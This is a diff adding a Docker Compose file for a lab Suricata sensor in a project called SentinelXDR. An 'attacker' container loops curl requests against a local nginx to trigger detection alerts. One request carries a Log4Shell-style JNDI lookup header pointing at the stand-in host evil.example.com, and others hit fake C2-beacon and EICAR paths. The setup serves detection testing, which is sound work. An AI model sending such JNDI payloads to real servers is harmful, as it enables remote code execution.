@@ -1,0 +1,55 @@
+# SentinelXDR — Dockerized Suricata sensor (no VM needed).
+#
+# Three tiny containers:
+#   * sensor-target : an nginx the attacker talks to (gives Suricata real HTTP to
+#                     inspect, fully offline).
+#   * suricata      : monitors its own eth0 in live mode with our custom rules and
+#                     writes eve.json to ./suricata/logs on the host.
+#   * attacker      : shares suricata's network namespace and generates malicious
+#                     traffic on a loop, so Suricata keeps producing alerts.
+#
+# The host-side shipper (scripts/ship_eve.py, via `.\dev.ps1 ship`) tails the
+# eve.json and posts alerts to the normalization service in the main stack.
+name: sentinelxdr-sensors
+
+services:
+  sensor-target:
+    image: nginx:alpine
+    networks: [sensors]
+
+  suricata:
+    image: jasonish/suricata:latest
+    command: ["-i", "eth0", "-S", "/rules/custom.rules", "-l", "/var/log/suricata", "-vvv"]
+    cap_add:
+      - NET_ADMIN
+      - NET_RAW
+    volumes:
+      - ./suricata/custom.rules:/rules/custom.rules:ro
+      - ./suricata/logs:/var/log/suricata
+    networks: [sensors]
+
+  attacker:
+    image: alpine:3.20
+    depends_on:
+      - suricata
+      - sensor-target
+    # Share Suricata's network stack so the traffic we generate crosses the exact
+    # interface Suricata is watching.
+    network_mode: "service:suricata"
+    command:
+      - sh
+      - -c
+      - |
+        apk add --no-cache curl >/dev/null 2>&1
+        echo "attacker: generating malicious traffic against sensor-target every 15s"
+        while true; do
+          curl -s -o /dev/null "http://sensor-target/c2/beacon" || true
+          curl -s -o /dev/null -H 'X-Exploit: $${jndi:ldap://evil.example.com/a}' "http://sensor-target/login" || true
+          curl -s -o /dev/null "http://sensor-target/download/eicar.com" || true
+          getent hosts evil.example.com >/dev/null 2>&1 || true
+          sleep 15
+        done
+
+networks:
+  sensors:
+    driver: bridge
